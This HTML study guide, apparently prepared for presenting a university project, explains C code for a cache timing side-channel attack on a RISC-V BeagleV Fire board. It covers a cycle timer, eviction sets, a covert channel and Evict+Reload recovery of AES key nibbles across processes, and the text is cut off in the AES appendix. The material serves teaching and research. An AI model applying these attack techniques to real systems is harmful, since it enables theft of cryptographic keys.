@@ -1,0 +1,560 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<title>Code Walkthrough — Micro-architectural Attacks on RISC-V (BeagleV Fire)</title>
+<style>
+  :root{ --ink:#1b1b1b; --muted:#555; --line:#dcdad2; --accent:#534AB7; --teal:#0F6E56;
+         --coral:#993C1D; --bg:#f6f5f0; --codebg:#1e1e2a; --codefg:#e8e8f0; }
+  *{ -webkit-print-color-adjust:exact; print-color-adjust:exact; box-sizing:border-box; }
+  html{ font-family:"Segoe UI",Helvetica,Arial,sans-serif; color:var(--ink); font-size:11pt; line-height:1.55; }
+  body{ margin:0; }
+  @page{ size:A4; margin:16mm 14mm; }
+  .wrap{ max-width:760px; margin:0 auto; padding:0 4mm; }
+  h1{ font-size:21pt; font-weight:600; margin:0 0 4px; }
+  h2{ font-size:15.5pt; font-weight:600; color:var(--accent); border-bottom:2px solid var(--line); padding-bottom:4px; margin:26px 0 8px; }
+  h3{ font-size:12.5pt; font-weight:600; margin:16px 0 6px; }
+  p{ margin:8px 0; }
+  code{ font-family:"Consolas","SF Mono",monospace; font-size:9.5pt; background:#ecebe4; padding:1px 4px; border-radius:3px; }
+  pre{ background:var(--codebg); color:var(--codefg); border-radius:7px; padding:11px 13px; overflow-x:auto;
+       font-family:"Consolas","SF Mono",monospace; font-size:9pt; line-height:1.45; margin:10px 0; }
+  pre .c{ color:#8a8aa0; }         /* comment */
+  pre .k{ color:#c792ea; }         /* keyword */
+  pre .s{ color:#c3e88d; }         /* string */
+  pre .n{ color:#f78c6c; }         /* number */
+  table{ border-collapse:collapse; width:100%; margin:10px 0; font-size:9.5pt; }
+  th,td{ border:1px solid var(--line); padding:5px 8px; text-align:left; vertical-align:top; }
+  th{ background:var(--bg); font-weight:600; }
+  .say{ background:#eef6f2; border-left:4px solid var(--teal); padding:9px 13px; border-radius:4px; margin:12px 0; }
+  .say b{ color:var(--teal); }
+  .q{ background:#faf0ea; border-left:4px solid var(--coral); padding:9px 13px; border-radius:4px; margin:12px 0; }
+  .q b{ color:var(--coral); }
+  .note{ background:var(--bg); border:1px solid var(--line); border-radius:6px; padding:9px 13px; margin:12px 0; }
+  .page-break{ page-break-before:always; }
+  ul,ol{ margin:8px 0 8px 2px; padding-left:22px; } li{ margin:4px 0; }
+  .toc a{ color:var(--ink); text-decoration:none; } .toc li{ margin:3px 0; }
+  .lead{ font-size:12pt; color:var(--muted); }
+  .kbd{ font-family:monospace; background:#ecebe4; border:1px solid #cfccc2; border-radius:3px; padding:0 4px; }
+</style>
+</head>
+<body>
+<div class="wrap">
+
+<h1>Code Walkthrough — Micro-architectural Attacks on RISC-V</h1>
+<p class="lead">A line-by-line companion to the BeagleV Fire cache side-channel project. Read top to
+bottom; each part gives the code, what every important line does, and a ready-to-say explanation.</p>
+
+<div class="note">
+<b>How to use this.</b> Each section has three things: the <b>code</b>, a <b>line-by-line</b> breakdown,
+and a green <b>"Say this"</b> box you can paraphrase out loud. Orange boxes answer likely questions.
+The full source of every program is in the repository's <code>src/</code> folder; here we show the parts
+that matter for understanding.
+</div>
+
+<h2>Contents</h2>
+<ol class="toc">
+  <li><a href="#big">The big picture in one page</a></li>
+  <li><a href="#timer">The timing primitive — <code>rdcycle</code> and <code>time_access</code></a></li>
+  <li><a href="#levels">Measuring latency at each level — L1, L2, DRAM</a></li>
+  <li><a href="#evict">Eviction — <code>thrash</code> and the eviction set</a></li>
+  <li><a href="#hitmiss">Seeing the cache — the hit/miss histogram</a></li>
+  <li><a href="#readout">Reading a byte out of the cache</a></li>
+  <li><a href="#covert">The two-process covert channel</a></li>
+  <li><a href="#aes">The AES victim and why round 1 leaks</a></li>
+  <li><a href="#attack">The key-recovery attack</a></li>
+  <li><a href="#twoproc">The two-process attack (real threat model)</a></li>
+  <li><a href="#aesint">Appendix: AES internals (how AES itself works)</a></li>
+  <li><a href="#glossary">Glossary &amp; quick answers</a></li>
+</ol>
+
+<!-- ============ 1 BIG PICTURE ============ -->
+<section class="page-break" id="big">
+<h2>1. The big picture in one page</h2>
+<p><b>Goal.</b> Recover a secret (an AES key) from a program <i>without reading its memory</i>, using only
+timing of the shared <b>cache</b>.</p>
+<p><b>The one fact.</b> Reading data that is in the cache is fast (5 cycles); reading data that is not is
+slow (~187 cycles). So by timing <i>my own</i> memory accesses I learn <b>which cache lines another
+program touched</b>.</p>
+<p><b>The link to AES.</b> Fast software AES uses lookup tables. In the first round it reads a table at
+index <code>plaintext ⊕ key</code>. A cache line holds 16 table entries, so seeing <i>which line</i>
+it read reveals the top 4 bits of <code>plaintext ⊕ key</code> — and since I choose the plaintext, the
+top 4 bits of the key byte.</p>
+<p><b>What was built, in order.</b></p>
+<table>
+<tr><th>#</th><th>Program</th><th>What it proves</th></tr>
+<tr><td>0</td><td><code>recon.sh</code></td><td>the machine's caches (sizes, latencies)</td></tr>
+<tr><td>1</td><td><code>phase1_hitmiss.c</code></td><td>we can tell a cache hit from a miss by timing</td></tr>
+<tr><td>2</td><td><code>latency_levels.c</code></td><td>the three latency levels: L1=5, L2=28, DRAM=187</td></tr>
+<tr><td>3</td><td><code>phase1_channel.c</code></td><td>read a whole byte out of cache state</td></tr>
+<tr><td>4</td><td><code>phase1_covert.c</code></td><td>two separate processes talk through the cache</td></tr>
+<tr><td>5</td><td><code>aes_ttable.c</code></td><td>a correct, attackable AES-128 (passes FIPS test)</td></tr>
+<tr><td>6</td><td><code>phase2_fast.c / all16.c</code></td><td>recover the AES key (16/16 nibbles)</td></tr>
+<tr><td>7</td><td><code>phase2_2proc.c</code></td><td>recover the key across a real process boundary</td></tr>
+</table>
+</section>
+
+<!-- ============ 2 TIMER ============ -->
+<section class="page-break" id="timer">
+<h2>2. The timing primitive</h2>
+<p>This is the engine. Everything else just calls <code>time_access</code> to ask "is this line hot or cold?"</p>
+<pre><span class="k">static inline</span> uint64_t rdcycle(<span class="k">void</span>){
+    uint64_t c;
+    __asm__ <span class="k">volatile</span>(<span class="s">"rdcycle %0"</span> : <span class="s">"=r"</span>(c));
+    <span class="k">return</span> c;
+}
+
+<span class="k">static inline</span> uint64_t time_access(<span class="k">const volatile</span> uint8_t *p){
+    uint64_t a, b;
+    uint8_t v;
+    __asm__ <span class="k">volatile</span>(<span class="s">"rdcycle %0"</span> : <span class="s">"=r"</span>(a) :: <span class="s">"memory"</span>);
+    v = *p;                                  <span class="c">// the one read we are timing</span>
+    __asm__ <span class="k">volatile</span>(<span class="s">"rdcycle %0"</span> : <span class="s">"=r"</span>(b) : <span class="s">"r"</span>(v) : <span class="s">"memory"</span>);
+    g_sink = v;
+    <span class="k">return</span> b - a;
+}</pre>
+
+<h3>Line by line</h3>
+<ul>
+<li><code>rdcycle</code> is a RISC-V instruction that reads the CPU's <b>cycle counter</b> — our stopwatch,
+1-cycle resolution.</li>
+<li><code>__asm__ volatile("rdcycle %0" : "=r"(c))</code> — inline assembly. <code>%0</code> is the first
+operand; <code>"=r"(c)</code> means "write (<code>=</code>) the result into a register (<code>r</code>),
+then store it into <code>c</code>". <code>volatile</code> forbids the compiler from moving or deleting it.</li>
+<li><code>const volatile uint8_t *p</code> — a pointer to the byte we time. <b><code>volatile</code> forces
+the read to actually happen</b> (the optimizer can't skip it).</li>
+<li>First <code>rdcycle</code> → <code>a</code> = clock before.</li>
+<li><code>v = *p;</code> — <b>the measured operation</b>: read the byte. In cache → fast; not → slow.</li>
+<li>Second <code>rdcycle</code> → <code>b</code> = clock after. The <code>"r"(v)</code> input forces the
+load to <i>finish</i> before this timestamp (a data dependency). <code>"memory"</code> stops reordering.</li>
+<li><code>g_sink = v;</code> — store the value to a global <code>volatile</code> so the optimizer can't
+delete the read as "useless".</li>
+<li><code>return b - a;</code> — elapsed cycles: ~5 = hit, ~187 = miss.</li>
+</ul>
+
+<div class="say"><b>Say this:</b> "<code>time_access</code> brackets a single memory read between two cycle-counter
+reads and returns the difference. All the <code>volatile</code> and <code>memory</code> markers exist to stop
+the compiler from reordering or deleting the read; the <code>"r"(v)</code> input forces the load to complete
+between the two timestamps. The result — about 5 cycles versus 187 — is how I tell a cache hit from a miss."</div>
+
+<div class="q"><b>If asked "why does it work so cleanly?":</b> the U54 is an <b>in-order</b> core, so a cache hit
+measured <b>exactly 5 cycles every time</b> (zero variance over 2000 runs). That stability is why a tiny
+timing difference is unambiguous.</div>
+</section>
+
+<!-- ============ 3 LEVELS ============ -->
+<section class="page-break" id="levels">
+<h2>3. Measuring latency at each level — L1, L2, DRAM</h2>
+<p>To measure a level's latency, keep the target line resident in <i>that</i> level and no faster one. The
+only thing that changes between the three loops is how much we evict first.</p>
+<pre><span class="c">// L1: no eviction -> line still in L1</span>
+<span class="k">for</span>(i...){ (<span class="k">void</span>)*target;              l1[i]=time_access(target); }
+<span class="c">// L2: evict from L1 only -> line served from L2</span>
+<span class="k">for</span>(i...){ (<span class="k">void</span>)*target; evict_l1();  l2[i]=time_access(target); }
+<span class="c">// DRAM: evict from L1 and L2 -> line served from memory</span>
+<span class="k">for</span>(i...){ (<span class="k">void</span>)*target; thrash();  dram[i]=time_access(target); }</pre>
+<table>
+<tr><th>Loop</th><th>Eviction before timing</th><th>Line ends up in</th><th>Measured</th></tr>
+<tr><td>L1</td><td>none</td><td>L1</td><td>5 cycles</td></tr>
+<tr><td>L2</td><td><code>evict_l1()</code> (24 congruent addresses)</td><td>L2</td><td>28 cycles</td></tr>
+<tr><td>DRAM</td><td><code>thrash()</code> (read 4 MB &gt; L2)</td><td>DRAM</td><td>187 cycles</td></tr>
+</table>
+<div class="say"><b>Say this:</b> "I measure each level by leaving the line resident in exactly that level.
+For L1 I just re-access it; for L2 I evict it from L1 only; for DRAM I evict it from both caches. The same
+timer then reports that level's latency, giving three separated peaks at 5, 28, and 187 cycles."</div>
+<div class="q"><b>The professor specifically asked for this.</b> The program <code>latency_levels.c</code> prints a
+histogram for each level — three visibly separate clusters. That picture is the direct answer.</div>
+</section>
+
+<!-- ============ 4 EVICTION ============ -->
+<section class="page-break" id="evict">
+<h2>4. Eviction — pushing a line out of the cache</h2>
+<p>To detect whether the victim touched a line, we first make it <b>cold</b> (not cached). With no flush
+instruction on RISC-V, we evict by filling the cache ourselves. Two ways:</p>
+
+<h3>4a. The crude way — <code>thrash</code></h3>
+<pre><span class="k">static void</span> thrash(<span class="k">void</span>){
+    uint8_t s=<span class="n">0</span>;
+    <span class="k">for</span>(size_t i=<span class="n">0</span>; i&lt;BIG; i+=<span class="n">64</span>) s += big[i];   <span class="c">// read one byte per 64 B line</span>
+    g_sink=s;
+}</pre>
+<ul>
+<li><code>BIG</code> is 4 MB — bigger than the 2 MB L2, so reading it all <b>displaces everything</b>,
+including our target.</li>
+<li><code>i += 64</code> steps one cache line at a time (64 bytes).</li>
+<li>Simple and total, but ~40,000 reads → milliseconds. Like emptying a whole car park to free one spot.</li>
+</ul>
+
+<h3>4b. The surgical way — the eviction set</h3>
+<pre><span class="k">static void</span> make_evset(<span class="k">const volatile void</span> *t){
+    uintptr_t off = (uintptr_t)t &amp; <span class="n">0xFC0</span>;              <span class="c">// bits 11:6 = the L1 set index</span>
+    <span class="k">for</span>(<span class="k">int</span> k=<span class="n">0</span>; k&lt;EV_N; k++)
+        evset[k] = evbuf + off + (size_t)k*<span class="n">4096</span>;      <span class="c">// same set, different lines</span>
+}
+<span class="k">static inline void</span> evict_l1(<span class="k">void</span>){
+    uint8_t s=<span class="n">0</span>;
+    <span class="k">for</span>(<span class="k">int</span> r=<span class="n">0</span>; r&lt;<span class="n">2</span>; r++)
+        <span class="k">for</span>(<span class="k">int</span> k=<span class="n">0</span>; k&lt;EV_N; k++) s += *evset[k];
+    g_sink=s;
+}</pre>
+<p><b>The math (this is the part professors love).</b> The L1 has 64 sets. Which set an address goes to is
+chosen by address <b>bits 6–11</b>. The value <code>0xFC0</code> in binary is <code>1111 1100 0000</code> —
+exactly bits 6–11. So <code>t &amp; 0xFC0</code> extracts the target's set.</p>
+<p>Now <code>4096 = 2<sup>12</sup></code>. Adding 4096 to an address changes only bit 12 and above — it
+<b>never touches bits 6–11</b>. So every address <code>off + k·4096</code> lands in the <b>same L1 set</b>
+as the target. The L1 set holds 8 lines (8 ways); touching <code>EV_N = 24</code> colliding addresses fills
+it and evicts the target — in ~24 reads instead of 40,000 (~1000× faster).</p>
+<div class="say"><b>Say this:</b> "An eviction set is a handful of addresses that map to the same cache set as
+my target. Because the L1 set index is address bits 6 to 11, any two addresses 4096 bytes apart share a set.
+I touch about 24 of them to fill the 8-way set and push my target out — surgically, without disturbing the
+rest of the cache, in under a microsecond."</div>
+<div class="q"><b>If asked "why does this only work for L1?":</b> L1's set-index bits (6–11) sit inside the
+4 KB page, so the virtual→physical translation doesn't change them. L2 uses bits up to 15, which <i>are</i>
+translated, so an L2 eviction set needs physical addresses (huge pages) — that is the Stage 2 work.</div>
+</section>
+
+<!-- ============ 5 HITMISS ============ -->
+<section class="page-break" id="hitmiss">
+<h2>5. Seeing the cache — the hit/miss histogram</h2>
+<p>The first experiment: time the same line when cached vs evicted, 2000 times each, and histogram both.</p>
+<pre><span class="c">// HIT: access the line, then time it (it is cached)</span>
+<span class="k">for</span>(i...){ (<span class="k">void</span>)*target; hit[i] = time_access(target); }
+<span class="c">// MISS: evict everything, then time it (it is not cached)</span>
+<span class="k">for</span>(i...){ thrash();      miss[i] = time_access(target); }</pre>
+<p><b>Result on the board:</b> every HIT = exactly 5 cycles; MISS clustered at ~187. A ~37× gap. This single
+experiment proves the whole premise: timing reveals cache residency.</p>
+<div class="say"><b>Say this:</b> "This is the proof-of-concept. I time one line when it's cached and when it's
+not. The two histograms don't overlap — 5 cycles versus ~187 — so a simple threshold around 100 tells hit
+from miss almost perfectly. Everything after this is built on that."</div>
+</section>
+
+<!-- ============ 6 READOUT ============ -->
+<section class="page-break" id="readout">
+<h2>6. Reading a byte out of the cache</h2>
+<p>One line carries one bit; eight lines carry a byte. "Chauffe" the lines for the 1-bits, then time all 8.</p>
+<pre><span class="c">// 8 slots, spaced so they fall in different sets</span>
+<span class="k">for</span>(<span class="k">int</span> i=<span class="n">0</span>;i&lt;<span class="n">8</span>;i++) slot[i] = chan + i*<span class="n">512</span>;
+...
+thrash();                                   <span class="c">// reset: all 8 slots cold (=0)</span>
+<span class="k">for</span>(<span class="k">int</span> i=<span class="n">0</span>;i&lt;<span class="n">8</span>;i++)
+    <span class="k">if</span>(secret &amp; (<span class="n">1</span>&lt;&lt;i)) (<span class="k">void</span>)*slot[i];       <span class="c">// SENDER: touch 1-bit slots</span>
+uint8_t recv=<span class="n">0</span>;
+<span class="k">for</span>(<span class="k">int</span> i=<span class="n">0</span>;i&lt;<span class="n">8</span>;i++)
+    <span class="k">if</span>(time_access(slot[i]) &lt; THRESHOLD) recv |= (<span class="n">1</span>&lt;&lt;i); <span class="c">// RECEIVER: fast=1</span></pre>
+<ul>
+<li><code>slot[i] = chan + i*512</code> — 8 lines, 512 bytes apart, so they sit in different cache sets and
+don't evict each other.</li>
+<li><code>thrash()</code> — makes all 8 cold, so any later "hot" is really from the sender.</li>
+<li><code>if(secret &amp; (1&lt;&lt;i)) (void)*slot[i];</code> — for each <b>1</b>-bit, read (warm) that slot.</li>
+<li><code>if(time_access(slot[i]) &lt; THRESHOLD) recv |= (1&lt;&lt;i);</code> — fast read → that bit was a 1.</li>
+</ul>
+<p><b>Result:</b> 99.65 % bit accuracy over 5000 bytes. This exact "which line is hot" readout is reused to
+read the AES table access later.</p>
+<div class="say"><b>Say this:</b> "I use eight cache lines as eight bits. The sender warms the lines for the
+1-bits; the receiver times all eight and rebuilds the byte from which ones are fast. The message never travels
+as data — only as the pattern of warm lines. This is the same readout the AES attack uses."</div>
+</section>
+
+<!-- ============ 7 COVERT ============ -->
+<section class="page-break" id="covert">
+<h2>7. The two-process covert channel</h2>
+<p>Now two <b>separate</b> processes, same core, sharing one memory page. The message rides on cache warmth;
+a counter <code>seq</code> only coordinates turns.</p>
+<pre>pid_t pid = fork();                          <span class="c">// child = sender, parent = receiver</span>
+<span class="k">if</span>(pid==<span class="n">0</span>){                                <span class="c">// ---- SENDER ----</span>
+    pin(CORE);
+    <span class="k">for</span>(<span class="k">int</span> i=<span class="n">0</span>;i&lt;N;i++){
+        uint8_t byte = rand()&amp;<span class="n">0xFF</span>;
+        <span class="k">while</span>(*seq != <span class="n">2</span>*i+<span class="n">1</span>) sched_yield();     <span class="c">// wait "go"</span>
+        <span class="k">for</span>(<span class="k">int</span> b=<span class="n">0</span>;b&lt;<span class="n">8</span>;b++)
+            <span class="k">if</span>(byte&amp;(<span class="n">1</span>&lt;&lt;b)) (<span class="k">void</span>)*slot[b];    <span class="c">// transmit via cache</span>
+        *seq = <span class="n">2</span>*i+<span class="n">2</span>;                         <span class="c">// signal "done"</span>
+    }
+} <span class="k">else</span> {                                   <span class="c">// ---- RECEIVER ----</span>
+    pin(CORE);
+    <span class="k">for</span>(<span class="k">int</span> i=<span class="n">0</span>;i&lt;N;i++){
+        thrash();                            <span class="c">// reset slots cold</span>
+        *seq = <span class="n">2</span>*i+<span class="n">1</span>;                         <span class="c">// tell sender "go"</span>
+        <span class="k">while</span>(*seq != <span class="n">2</span>*i+<span class="n">2</span>) sched_yield();     <span class="c">// wait "done"</span>
+        <span class="k">for</span>(<span class="k">int</span> b=<span class="n">0</span>;b&lt;<span class="n">8</span>;b++)
+            <span class="k">if</span>(time_access(slot[b])&lt;THRESH) recv|=(<span class="n">1</span>&lt;&lt;b); <span class="c">// decode</span>
+    }
+}</pre>
+<ul>
+<li><code>fork()</code> splits into two real processes (two PIDs). Child is the sender, parent the receiver.</li>
+<li><code>pin(CORE)</code> ties both to core 1 so they share one L1 cache.</li>
+<li><code>*seq</code> is one shared counter used as a traffic light: receiver writes an odd value ("go"),
+sender writes the next even value ("done"). <code>sched_yield()</code> hands the single core to the other
+process while waiting.</li>
+<li>The receiver's order is strict: <b>reset → let sender transmit → decode.</b> That is why the handshake
+exists — two processes on one core must take turns in exactly that order.</li>
+<li><code>seq</code> only ever holds turn numbers (0,1,2,3…). The <b>data</b> is entirely in which slots are
+warm.</li>
+</ul>
+<p><b>Result:</b> 2000 bytes sent between two isolated processes at 98.98 % bit accuracy.</p>
+<div class="say"><b>Say this:</b> "Two separate processes, no pipe or socket. The sender warms cache lines; the
+receiver times them. A shared counter only coordinates whose turn it is — it never carries the message. This
+proves that two isolated programs can communicate through the cache alone, which is the Stage 1 goal."</div>
+</section>
+
+<!-- ============ 8 AES ============ -->
+<section class="page-break" id="aes">
+<h2>8. The AES victim and why round 1 leaks</h2>
+<p>We attack table-based AES. Four 1 KB tables (<code>Te0..Te3</code>) turn each round into table lookups.
+The round loop:</p>
+<pre><span class="c">// state words s0..s3; each round reads the tables and XORs the round key</span>
+t0 = Te0[s0&gt;&gt;<span class="n">24</span>] ^ Te1[(s1&gt;&gt;<span class="n">16</span>)&amp;<span class="n">0xff</span>] ^ Te2[(s2&gt;&gt;<span class="n">8</span>)&amp;<span class="n">0xff</span>] ^ Te3[s3&amp;<span class="n">0xff</span>] ^ RK[<span class="n">4</span>*r+<span class="n">0</span>];
+t1 = Te0[s1&gt;&gt;<span class="n">24</span>] ^ Te1[(s2&gt;&gt;<span class="n">16</span>)&amp;<span class="n">0xff</span>] ^ Te2[(s3&gt;&gt;<span class="n">8</span>)&amp;<span class="n">0xff</span>] ^ Te3[s0&amp;<span class="n">0xff</span>] ^ RK[<span class="n">4</span>*r+<span class="n">1</span>];
+<span class="c">// ... t2, t3 similar ...</span></pre>
+<p><b>Why the first round leaks.</b> At the start, the state is just <code>plaintext ⊕ key</code>. So in round
+1, <code>Te0</code> is read at index <code>p[i] ⊕ k[i]</code>. A 64-byte cache line holds 16 four-byte entries,
+so the <b>line</b> accessed is <code>(p[i] ⊕ k[i]) &gt;&gt; 4</code>. Because XOR is bitwise:</p>
+<pre>(p[i] ^ k[i]) &gt;&gt; 4  =  (p[i] &gt;&gt; 4) ^ (k[i] &gt;&gt; 4)</pre>
+<p>If I watch one line and vary the top nibble of <code>p[i]</code>, the line is always hit exactly when
+<code>p[i]</code>'s top nibble equals <code>k[i]</code>'s top nibble → that reveals the <b>top 4 bits of the
+key byte</b>.</p>
+<p>Which key byte maps to which table (from the index positions above):</p>
+<table>
+<tr><th>Key bytes</th><th>Table (round 1)</th></tr>
+<tr><td>0, 4, 8, 12</td><td>Te0</td></tr><tr><td>1, 5, 9, 13</td><td>Te1</td></tr>
+<tr><td>2, 6, 10, 14</td><td>Te2</td></tr><tr><td>3, 7, 11, 15</td><td>Te3</td></tr>
+</table>
+<div class="note"><b>We verified the AES is correct</b> before attacking it: encrypting the standard FIPS-197
+test vector reproduced the official ciphertext exactly. So the "ground truth" key we compare against is real.</div>
+<div class="say"><b>Say this:</b> "The victim is standard table-based AES. In the first round the lookup index
+is plaintext XOR key, and the cache line reveals its top four bits. Since XOR is bitwise, the line a key byte
+touches is the top nibble of plaintext XORed with the top nibble of the key — so choosing the plaintext and
+seeing the line gives me the key's top nibble. Each of the four tables covers four of the sixteen key bytes."</div>
+</section>
+
+<!-- ============ 9 ATTACK ============ -->
+<section class="page-break" id="attack">
+<h2>9. The key-recovery attack</h2>
+<p>For each key byte: sweep the plaintext byte's top nibble, and find the one that always hits the watched
+line. The core loop (<code>phase2_all16.c</code>):</p>
+<pre><span class="k">for</span>(<span class="k">int</span> n=<span class="n">0</span>; n&lt;<span class="n">16</span>; n++){                 <span class="c">// candidate top nibble</span>
+    <span class="k">int</span> hits=<span class="n">0</span>;
+    <span class="k">for</span>(<span class="k">int</span> s=<span class="n">0</span>; s&lt;SAMPLES; s++){
+        <span class="k">for</span>(<span class="k">int</span> i=<span class="n">0</span>;i&lt;<span class="n">16</span>;i++) pt[i]=rand()&amp;<span class="n">0xFF</span>; <span class="c">// random plaintext</span>
+        pt[j] = (n&lt;&lt;<span class="n">4</span>) | (rand()&amp;<span class="n">0xF</span>);          <span class="c">// fix byte j's top nibble = n</span>
+        evict_l1();                            <span class="c">// make watched line cold</span>
+        aes_encrypt(pt, ct);                   <span class="c">// victim touches the tables</span>
+        g_sink ^= ct[<span class="n">0</span>]^ct[<span class="n">7</span>]^ct[<span class="n">15</span>];           <span class="c">// use ct -> keep AES alive</span>
+        <span class="k">if</span>(time_access(mon) &lt; thresh) hits++;   <span class="c">// was the line hot?</span>
+    }
+    rate[n] = (<span class="k">double</span>)hits/SAMPLES;
+    <span class="k">if</span>(rate[n] &gt; rate[best]) best=n;
+}
+recovered_nibble = MON_LINE ^ best;            <span class="c">// line ^ winning nibble</span></pre>
+<ul>
+<li><b>Random other bytes</b> turn rounds 2–10 into uniform noise, so only byte <code>j</code>'s round-1
+access correlates with <code>n</code>.</li>
+<li><code>evict_l1()</code> then <code>aes_encrypt()</code> then <code>time_access(mon)</code> is exactly
+<b>Evict + (victim runs) + Reload</b>.</li>
+<li>The nibble <code>n</code> with the highest hit-rate is the match → the key nibble is
+<code>MON_LINE ^ best</code>.</li>
+<li><code>g_sink ^= ct[...]</code> is the crucial bug-fix: without using the ciphertext, <code>-O2</code>
+deletes the whole encryption as dead code and the signal vanishes.</li>
+</ul>
+<p><b>Result:</b> 16 / 16 key-byte nibbles recovered in 4.8 s — the full round-1 result (128-bit key → 64-bit).</p>
+<div class="say"><b>Say this:</b> "For each key byte I try all 16 possible top nibbles. For each guess I run many
+encryptions with that nibble fixed and the rest of the plaintext random, evicting the watched table line
+before each and timing it after. The guess whose line is <i>always</i> hot is the key's nibble, because only
+the matching value forces the first-round access onto that line. I recovered all 16 nibbles correctly."</div>
+<div class="q"><b>If asked "why only the top nibble?":</b> a cache line holds 16 entries, so the line reveals the
+top 4 bits of the index, i.e. 4 bits per byte = 64 of 128 bits. The rest needs a second-round extension or a
+small brute force.</div>
+</section>
+
+<!-- ============ 10 TWO-PROC ATTACK ============ -->
+<section class="page-break" id="twoproc">
+<h2>10. The two-process attack (real threat model)</h2>
+<p>Now the key lives in a <b>separate victim process</b> and the attacker never reads it. They share only the
+<code>Te</code> tables (a shared library's read-only tables) in one <code>mmap</code> region.</p>
+<pre><span class="c">// shared control block: handshake + chosen plaintext + (for scoring) the key</span>
+<span class="k">typedef struct</span> { <span class="k">volatile</span> uint64_t req, ack; <span class="k">volatile int</span> finished;
+                  <span class="k">volatile</span> uint8_t pt[<span class="n">16</span>], truth[<span class="n">16</span>]; } ctrl_t;
+
+<span class="c">// VICTIM (child): holds secret key, encrypts on request</span>
+<span class="k">while</span>(<span class="n">1</span>){
+    <span class="k">while</span>(ctrl-&gt;req==a){ <span class="k">if</span>(ctrl-&gt;finished) _exit(<span class="n">0</span>); sched_yield(); }
+    a=ctrl-&gt;req;
+    <span class="k">for</span>(i) in[i]=ctrl-&gt;pt[i];
+    aes_encrypt(in, out);                      <span class="c">// touches the SHARED tables</span>
+    ctrl-&gt;ack=a;                               <span class="c">// "done"</span>
+}
+
+<span class="c">// ATTACKER (parent): one measurement</span>
+<span class="k">for</span>(i) ctrl-&gt;pt[i]=rand()&amp;<span class="n">0xFF</span>; ctrl-&gt;pt[j]=(n&lt;&lt;<span class="n">4</span>)|(rand()&amp;<span class="n">0xF</span>);
+evict_l1();                                    <span class="c">// evict the watched shared line</span>
+ctrl-&gt;req=++rc;                                <span class="c">// ask victim to encrypt</span>
+<span class="k">while</span>(ctrl-&gt;ack!=rc) sched_yield();            <span class="c">// wait</span>
+<span class="k">if</span>(time_access(mon)&lt;thresh) hits++;            <span class="c">// reload the watched line</span></pre>
+<ul>
+<li>The tables are in shared memory, so attacker and victim touch the <b>same physical cache lines</b> —
+that is what makes cross-process Evict+Reload possible.</li>
+<li>The victim's key (<code>kv[]</code>) is generated in the child from its own random seed and never sent to
+the parent; <code>ctrl-&gt;truth</code> is read only at the end, to score.</li>
+<li><code>req</code>/<code>ack</code> are the same handshake idea as <code>seq</code>.</li>
+<li>Same Evict → request encrypt → Reload pattern, now across processes.</li>
+</ul>
+<p><b>Key engineering lesson.</b> A first version used the big <code>thrash</code> and reached only 13/16,
+because each sample cost ~21 ms so we couldn't afford enough samples to beat the cross-process noise. Switching
+to the <b>fast L1 eviction set</b> made each sample ~1000× cheaper, so 8000 samples per nibble became
+affordable → <b>16 / 16 across the process boundary in 58 s.</b></p>
+<div class="say"><b>Say this:</b> "Here the victim is a separate process holding the key; the attacker only
+evicts and times lines of the shared tables. With the key confined to the victim's memory, I still recovered
+all 16 nibbles. The lesson was that a cheap-but-noisy probe, which lets me take thousands of samples, beats an
+expensive-but-clean probe that only lets me take a few hundred."</div>
+</section>
+
+<!-- ============ 11 AES INTERNALS ============ -->
+<section class="page-break" id="aesint">
+<h2>11. Appendix: AES internals (how AES itself works)</h2>
+<p>This appendix explains how our AES victim is <i>built</i>, so you can answer "explain your AES, not just
+the attack." You do not need the deep math for the attack — but knowing it shows mastery.</p>
+
+<h3>11.1 The shape of AES-128</h3>
+<p>AES-128 encrypts a 16-byte block with a 16-byte key in <b>10 rounds</b>. The 16 bytes are treated as a
+4×4 matrix of bytes called the <b>state</b>. Each round mixes the state with four operations:</p>
+<ul>
+<li><b>SubBytes</b> — replace each byte via a fixed 256-entry lookup table, the <b>S-box</b> (adds non-linearity).</li>
+<li><b>ShiftRows</b> — rotate the rows of the 4×4 state by 0,1,2,3 (spreads bytes across columns).</li>
+<li><b>MixColumns</b> — mix the 4 bytes of each column with a fixed matrix (spreads within a column).</li>
+<li><b>AddRoundKey</b> — XOR in that round's 16-byte round key.</li>
+</ul>
+<p>Rounds 1–9 do all four; the <b>last round (10) skips MixColumns</b>. The clever part of fast AES is that
+SubBytes + ShiftRows + MixColumns of a whole round can be precomputed into four lookup tables, so each round
+becomes 16 table reads and some XORs. Those tables are the <code>Te0..Te3</code> we attack.</p>
+
+<h3>11.2 Building the tables — <code>aes_init</code></h3>
+<pre><span class="k">static inline</span> uint8_t xtime(uint8_t x){
+    <span class="k">return</span> (uint8_t)((x&lt;&lt;<span class="n">1</span>) ^ ((x&gt;&gt;<span class="n">7</span>)*<span class="n">0x1b</span>));   <span class="c">// multiply by 2 in GF(2^8)</span>
+}
+<span class="k">static void</span> aes_init(<span class="k">void</span>){
+    <span class="k">for</span>(<span class="k">int</span> x=<span class="n">0</span>; x&lt;<span class="n">256</span>; x++){
+        uint8_t s = sbox[x];           <span class="c">// SubBytes output</span>
+        uint8_t s2 = xtime(s);         <span class="c">// 2*s   (for MixColumns)</span>
+        uint8_t s3 = s2 ^ s;           <span class="c">// 3*s = 2*s XOR s</span>
+        uint32_t t = ((uint32_t)s2&lt;&lt;<span class="n">24</span>)|((uint32_t)s&lt;&lt;<span class="n">16</span>)|((uint32_t)s&lt;&lt;<span class="n">8</span>)|s3;
+        Te0[x]=t;                      <span class="c">// column = (2s, s, s, 3s)</span>
+        Te1[x]=ROTR32(t,<span class="n">8</span>);            <span class="c">// same column, rotated</span>
+        Te2[x]=ROTR32(t,<span class="n">16</span>);
+        Te3[x]=ROTR32(t,<span class="n">24</span>);
+    }
+}</pre>
+<ul>
+<li><b><code>xtime</code> = "multiply by 2" in AES's special arithmetic (the field GF(2⁸)).</b> Shift left by
+1; if the top bit was set (overflow past 8 bits), XOR with <code>0x1b</code> to fold it back. This is how
+MixColumns multiplies bytes. <code>3*s</code> is just <code>2*s XOR s</code>.</li>
+<li><code>Te0[x] = (2·S[x], S[x], S[x], 3·S[x])</code> packed into one 32-bit word. Those four numbers are
+exactly the MixColumns matrix applied to a single substituted byte — so one table read does SubBytes <i>and</i>
+one column of MixColumns at once.</li>
+<li><code>Te1,Te2,Te3</code> are the same values <b>rotated</b> (<code>ROTR32</code> = rotate the 32-bit word).
+They exist because the MixColumns matrix is circulant and ShiftRows rotates the bytes — so the other three
